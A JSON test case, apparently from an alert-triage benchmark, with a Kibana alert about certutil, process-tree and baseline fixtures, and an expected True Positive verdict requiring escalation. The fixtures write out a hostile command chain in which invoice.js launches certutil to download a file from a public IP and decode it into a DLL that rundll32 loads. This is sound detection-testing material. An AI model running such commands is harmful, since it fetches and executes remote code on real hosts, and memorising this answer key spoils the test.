@@ -1,0 +1,138 @@
+{
+ "name": "certutil_urlcache_download_tp",
+ "tags": [
+  "malicious"
+ ],
+ "why": "certutil downloads a text file from a public IP into C:\\Users\\Public and decodes it into a DLL.",
+ "alert": {
+  "_id": "case-certutil_urlcache_download_tp",
+  "_source": {
+   "@timestamp": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.original_time": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.rule.rule_id": "fd70c98a-c410-42dc-a2e3-761c71848acf",
+   "kibana.alert.rule.name": "Suspicious CertUtil Commands",
+   "kibana.alert.rule.type": "eql",
+   "kibana.alert.severity": "medium",
+   "kibana.alert.risk_score": 47,
+   "kibana.alert.reason": "process event with process certutil.exe, by sclark on ws-090 created medium alert Suspicious CertUtil Commands.",
+   "kibana.alert.rule.threat": [
+    {
+     "framework": "MITRE ATT&CK",
+     "tactic": {
+      "name": "Defense Evasion"
+     },
+     "technique": []
+    }
+   ],
+   "host": {
+    "name": "ws-090",
+    "os": {
+     "name": "Windows"
+    }
+   },
+   "process": {
+    "name": "certutil.exe",
+    "executable": "C:\\Windows\\System32\\certutil.exe",
+    "command_line": "certutil -urlcache -split -f http://185.220.101.47/p.txt C:\\Users\\Public\\p.txt && certutil -decode C:\\Users\\Public\\p.txt C:\\Users\\Public\\svc.dll",
+    "entity_id": "{CU-2}",
+    "parent": {
+     "name": "cmd.exe",
+     "executable": "C:\\Windows\\System32\\cmd.exe",
+     "command_line": "cmd.exe /c certutil -urlcache ...",
+     "entity_id": "{PARENT-0001}"
+    },
+    "code_signature": {
+     "trusted": true,
+     "subject_name": "Microsoft Windows"
+    }
+   },
+   "user": {
+    "name": "sclark"
+   },
+   "event": {
+    "category": [
+     "process"
+    ],
+    "type": [
+     "start"
+    ]
+   }
+  }
+ },
+ "fixtures": {
+  "get_process_tree": [
+   {
+    "match": {},
+    "result": {
+     "process": {
+      "process.name": "certutil.exe",
+      "process.command_line": "certutil -urlcache -split -f http://185.220.101.47/p.txt C:\\Users\\Public\\p.txt ...",
+      "user.name": "sclark"
+     },
+     "ancestors_oldest_last": [
+      {
+       "process.name": "cmd.exe",
+       "process.command_line": "cmd.exe /c certutil -urlcache ...",
+       "user.name": "sclark"
+      },
+      {
+       "process.name": "wscript.exe",
+       "process.command_line": "wscript.exe C:\\Users\\sclark\\Downloads\\invoice.js",
+       "user.name": "sclark"
+      }
+     ],
+     "children": [
+      {
+       "process.name": "rundll32.exe",
+       "process.command_line": "rundll32.exe C:\\Users\\Public\\svc.dll,DllRegisterServer",
+       "count": 1
+      }
+     ],
+     "children_total": 1,
+     "children_distinct": 1
+    }
+   }
+  ],
+  "get_baseline": [
+   {
+    "match": {},
+    "result": {
+     "scope": "all hosts",
+     "days": 30,
+     "total_executions": 0,
+     "distinct_hosts": 0,
+     "days_with_activity": 0,
+     "first_seen": null,
+     "last_seen": "2026-11-18T09:14:07.000Z",
+     "top_users": [],
+     "top_parents": []
+    }
+   }
+  ],
+  "get_related_alerts": [
+   {
+    "match": {},
+    "result": {
+     "total_alerts": 1,
+     "distinct_rules": 1,
+     "rules": [
+      {
+       "rule": "Suspicious CertUtil Commands",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Defense Evasion"
+       ]
+      }
+     ],
+     "note": "includes the alert under investigation itself"
+    }
+   }
+  ]
+ },
+ "expected": {
+  "verdict": "True Positive",
+  "acceptable": [],
+  "must_escalate": true
+ }
+}
